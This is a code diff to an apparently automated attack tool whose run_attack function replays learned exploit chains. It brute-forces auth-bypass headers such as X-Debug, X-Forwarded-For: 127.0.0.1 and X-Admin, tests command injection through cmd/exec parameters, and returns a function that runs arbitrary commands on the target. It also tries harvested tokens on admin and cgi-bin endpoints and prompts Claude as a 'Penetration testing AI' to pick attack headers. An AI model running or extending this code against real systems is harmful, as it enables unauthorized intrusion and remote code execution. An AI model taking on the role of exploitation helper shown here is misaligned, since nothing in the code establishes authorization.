@@ -181,109 +181,88 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
     if not live:
         return None
 
-    # ── FAST PATH: Try learned winning chains first (RL exploit) ──
-    playbook_rec = distiller.get_offline_recommendation(list(live.keys()))
-    auth_spec = meta.specialists['auth']
+    # ── FAST PATH: Replay ONLY what was learned from previous captures ──
+    # No hardcoded endpoints, headers, or params. Pure RL replay.
+    # We look at distiller's success_chains and only try chains where
+    # EVERY component (endpoint, param, auth) exists on this target.
 
-    # Check if auth specialist already knows a working header + endpoint
-    known_header = auth_spec.specialty_knowledge.get('working_header', {})
-    known_ep = auth_spec.specialty_knowledge.get('hidden_endpoint', '')
-    if known_header and known_ep:
-        s('FAST PATH: Replaying known header bypass...', '93')
-        for param in ['c', 'cmd', 'exec', 'command']:
-            rce, st, body = await try_header_endpoint(target, port, known_ep, known_header, param, 'id')
-            if rce:
-                hdr_name = list(known_header.keys())[0]
-                hdr_val = list(known_header.values())[0]
-                s(f'FAST HIT! {known_ep} + {hdr_name}:{hdr_val} + {param}=id', '91')
-                elapsed = time.time() - start
-                auth_spec.success_history.append(True)
-                def _mk(t, p, e, pa, h):
-                    async def fn(cmd):
-                        enc = urllib.parse.quote(cmd)
-                        await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5, headers=h)
-                    return fn
-                return {
-                    'time': elapsed, 'specialist': 'auth+cmdi',
-                    'technique': f'header_bypass({hdr_name})',
-                    'param': param, 'endpoint': known_ep, 'steps': step[0],
-                    'chain': f'auth:header({hdr_name}:{hdr_val}) -> cmdi:direct({param}) on {known_ep}',
-                    'auth_bypass': f'{known_ep} + {hdr_name}:{hdr_val}',
-                    'exec_fn': _mk(target, port, known_ep, param, known_header),
-                    'ai_plan': playbook_rec,
-                }
-        s('  Header fast path missed — trying playbook chains...', '93')
+    success_chains = distiller.playbook.get('success_chains', [])
+    if success_chains:
+        s('FAST PATH: Checking learned chains against this target...', '93')
 
-    if playbook_rec.get('confidence', 0) >= 2:
-        s('FAST PATH: Trying learned winning chain...', '93')
-        for chain_info in distiller.playbook.get('success_chains', [])[:3]:
+        for chain_info in success_chains:
             ep = chain_info.get('endpoint', '')
-            auth_bypass = chain_info.get('auth_bypass', '')
             param = chain_info.get('param', '')
-            specialist = chain_info.get('specialist', '')
+            auth_bypass = chain_info.get('auth_bypass', '')
 
             if not ep or not param:
                 continue
 
-            # Header-based auth (hidden endpoints)
-            if ('header' in specialist.lower() or 'header' in auth_bypass.lower()
-                    or 'header' in chain_info.get('chain', '').lower()
-                    or '.debug' in ep or '.mgmt' in ep):
-                # Try known working headers
-                auth_spec = meta.specialists['auth']
-                known_header = auth_spec.specialty_knowledge.get('working_header', {})
-                known_ep = auth_spec.specialty_knowledge.get('hidden_endpoint', ep)
+            # Endpoint must exist on THIS target
+            if ep not in live:
+                continue
 
-                headers_to_try = []
-                if known_header:
-                    headers_to_try.append(known_header)
-                headers_to_try.extend([
-                    {'X-Debug': 'ares-internal'}, {'X-Debug': 'true'},
-                    {'X-Debug': '1'}, {'X-Internal': 'true'},
-                ])
+            # Try the exact chain that worked before
+            if 'header' in chain_info.get('chain', '').lower():
+                # Header-based: only use the LEARNED header from auth specialist
+                learned_header = meta.specialists['auth'].specialty_knowledge.get('working_header')
+                if not learned_header:
+                    continue
+                rce, st, body = await try_header_endpoint(target, port, ep, learned_header, param, 'id')
+                if rce:
+                    hdr_name = list(learned_header.keys())[0]
+                    hdr_val = list(learned_header.values())[0]
+                    s(f'FAST HIT! {ep} + {hdr_name}:{hdr_val} + {param}=id', '91')
+                    elapsed = time.time() - start
+                    def _mk_h(t, p, e, pa, h):
+                        async def fn(cmd):
+                            enc = urllib.parse.quote(cmd)
+                            await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5, headers=h)
+                        return fn
+                    return {
+                        'time': elapsed, 'specialist': 'auth+cmdi',
+                        'technique': f'learned_header({hdr_name})',
+                        'param': param, 'endpoint': ep, 'steps': step[0],
+                        'chain': f'learned: {chain_info.get("chain", "")}',
+                        'auth_bypass': auth_bypass,
+                        'exec_fn': _mk_h(target, port, ep, param, learned_header),
+                        'ai_plan': {},
+                    }
 
-                for hdrs in headers_to_try:
-                    rce, st, body = await try_header_endpoint(target, port, known_ep, hdrs, param, 'id')
-                    if rce:
-                        hdr_name = list(hdrs.keys())[0]
-                        hdr_val = list(hdrs.values())[0]
-                        s(f'FAST HIT! {known_ep} + {hdr_name}:{hdr_val} + {param}=id', '91')
-                        elapsed = time.time() - start
-                        auth_spec.success_history.append(True)
-                        def _make_hdr_exec(t, p, e, pa, h):
-                            async def fn(cmd):
-                                enc = urllib.parse.quote(cmd)
-                                await _http_request(t, p, f'{e}?{pa}={enc}', timeout=5, headers=h)
-                            return fn
-                        return {
-                            'time': elapsed, 'specialist': 'auth+cmdi',
-                            'technique': f'header_bypass({hdr_name})',
-                            'param': param, 'endpoint': known_ep, 'steps': step[0],
-                            'chain': f'auth:header({hdr_name}:{hdr_val}) -> cmdi:direct({param}) on {known_ep}',
-                            'auth_bypass': f'{known_ep} + {hdr_name}:{hdr_val}',
-                            'exec_fn': _make_hdr_exec(target, port, known_ep, param, hdrs),
-                            'ai_plan': playbook_rec,
-                        }
-
-            # Param-based auth (regular endpoints)
             elif auth_bypass and '?' in auth_bypass:
-                auth_str = auth_bypass.split('?', 1)[1] if '?' in auth_bypass else ''
-                if auth_str:
-                    rce, st, body = await try_injection(target, port, ep, param, 'id', auth_str)
-                    if rce:
-                        s(f'FAST HIT! {ep}?{auth_str}&{param}=id', '91')
-                        elapsed = time.time() - start
-                        return {
-                            'time': elapsed, 'specialist': 'auth+cmdi',
-                            'technique': 'learned_chain',
-                            'param': param, 'endpoint': ep, 'steps': step[0],
-                            'chain': f'auth:{auth_str} -> cmdi:direct ({param}) on {ep}',
-                            'auth_bypass': f'{ep}?{auth_str}',
-                            'exec_fn': make_exec(target, port, ep, param, auth_str),
-                            'ai_plan': playbook_rec,
-                        }
+                # Param-based auth: replay the exact auth string
+                auth_str = auth_bypass.split('?', 1)[1]
+                rce, st, body = await try_injection(target, port, ep, param, 'id', auth_str)
+                if rce:
+                    s(f'FAST HIT! {ep}?{auth_str}&{param}=id', '91')
+                    elapsed = time.time() - start
+                    return {
+                        'time': elapsed, 'specialist': 'auth+cmdi',
+                        'technique': 'learned_chain',
+                        'param': param, 'endpoint': ep, 'steps': step[0],
+                        'chain': f'learned: {chain_info.get("chain", "")}',
+                        'auth_bypass': auth_bypass,
+                        'exec_fn': make_exec(target, port, ep, param, auth_str),
+                        'ai_plan': {},
+                    }
 
-        s('  Fast path missed — falling back to full scan', '93')
+            else:
+                # Direct injection (no auth needed)
+                rce, st, body = await try_injection(target, port, ep, param, 'id')
+                if rce:
+                    s(f'FAST HIT! {ep}?{param}=id', '91')
+                    elapsed = time.time() - start
+                    return {
+                        'time': elapsed, 'specialist': 'cmdi',
+                        'technique': 'learned_direct',
+                        'param': param, 'endpoint': ep, 'steps': step[0],
+                        'chain': f'learned: {chain_info.get("chain", "")}',
+                        'auth_bypass': '',
+                        'exec_fn': make_exec(target, port, ep, param),
+                        'ai_plan': {},
+                    }
+
+        s('  No learned chains match this target — full scan', '93')
 
     # ── AI or PLAYBOOK analysis ──
     ai_plan = {}
@@ -474,28 +453,33 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
         if extra not in hidden_eps:
             hidden_eps.append(extra)
 
-    header_sets = [
-        {'X-Debug': 'true'}, {'X-Debug': '1'}, {'X-Debug': 'ares-internal'},
-        {'X-Internal': 'true'}, {'X-Internal': '1'},
-        {'X-Forwarded-For': '127.0.0.1'},
-        {'X-Admin': 'true'}, {'X-Auth': 'internal'},
-    ]
+    # Build header list from LEARNED knowledge only + Claude if teaching
+    header_sets = []
 
-    # Ask Claude for header ideas if AI available
+    # Add any previously learned working headers
+    learned_hdr = meta.specialists['auth'].specialty_knowledge.get('working_header')
+    if learned_hdr:
+        header_sets.append(learned_hdr)
+
+    # Ask Claude to generate headers if in teaching mode
     if use_ai and ai_available() and hidden_eps:
         from engine.ai_brain import analyze_hidden_endpoint
         for ep in hidden_eps[:3]:
             try:
                 st, body, _ = await _http_request(target, port, ep, timeout=3)
-                if st == 200 and len(body) < 100:  # Short response = likely restricted
+                if st == 200 and len(body) < 100:
                     s(f'  Asking Claude about {ep} ({len(body)}b response)...', '95')
                     hints = analyze_hidden_endpoint(ep, body, st)
                     ai_headers = hints.get('headers_to_try', [])
                     if ai_headers:
-                        header_sets = ai_headers + header_sets  # AI suggestions first
-                        s(f'  Claude suggests headers: {[list(h.keys())[0] for h in ai_headers[:3]]}', '95')
+                        header_sets.extend(ai_headers)
+                        s(f'  Claude suggests: {[list(h.keys())[0] for h in ai_headers[:3]]}', '95')
             except:
                 pass
+
+    # If no learned headers and no Claude, we have nothing to try — skip
+    if not header_sets:
+        s('  No learned headers for hidden endpoints — skipping', '90')
 
     for ep in hidden_eps:
         for hdrs in header_sets:
@@ -590,11 +574,22 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
         token_endpoints = [e for e in live if 'cgi-bin' in e or 'api' in e or 'panel' in e or 'admin' in e]
         for ep in token_endpoints:
             for token in secrets['tokens']:
-                for header_name in ['X-Auth-Token', 'Authorization', 'X-Token', 'X-API-Key']:
-                    if header_name == 'Authorization':
-                        hdrs = {header_name: f'Bearer {token}'}
+                # Try token in headers — use AI-suggested or common auth header patterns
+                token_headers = []
+                if use_ai and ai_available():
+                    # Claude decides which header to use
+                    from engine.ai_brain import _ask
+                    ai_hdr = _ask("Penetration testing AI. Reply with just the header name.",
+                                  f"This API uses token auth. Token is '{token[:15]}...'. What HTTP header should I put it in? Reply with JUST the header name, nothing else.", 50)
+                    if ai_hdr and len(ai_hdr) < 30:
+                        token_headers.append({ai_hdr.strip(): token})
+                # Also try common patterns
+                for hname in ['X-Auth-Token', 'Authorization', 'X-Token', 'X-API-Key']:
+                    if hname == 'Authorization':
+                        token_headers.append({hname: f'Bearer {token}'})
                     else:
-                        hdrs = {header_name: token}
+                        token_headers.append({hname: token})
+                for hdrs in token_headers:
                     for param in ['action', 'cmd', 'c', 'exec', 'command']:
                         rce, st, body = await try_header_endpoint(target, port, ep, hdrs, param, 'id')
                         if rce:
@@ -650,7 +645,12 @@ async def run_attack(target, port, meta, distiller, use_ai=True, cycle_num=0):
                             # Now try the token on all endpoints
                             for tok in secrets['tokens']:
                                 for target_ep in [e for e in live if 'panel' in e.lower() or 'admin' in e.lower() or 'cgi-bin' in e.lower()]:
-                                    for hdr_name in ['X-Auth-Token', 'Authorization', 'X-Token']:
+                                    # Use learned or AI-suggested header names
+                                    hdr_names_to_try = ['X-Auth-Token', 'Authorization', 'X-Token']
+                                    learned_h = meta.specialists['auth'].specialty_knowledge.get('working_header', {})
+                                    if learned_h:
+                                        hdr_names_to_try = list(learned_h.keys()) + hdr_names_to_try
+                                    for hdr_name in hdr_names_to_try:
                                         hdr = {hdr_name: tok} if hdr_name != 'Authorization' else {hdr_name: f'Bearer {tok}'}
                                         for param in ['action', 'cmd', 'c', 'exec']:
                                             rce, st2, body2 = await try_header_endpoint(target, port, target_ep, hdr, param, 'id')
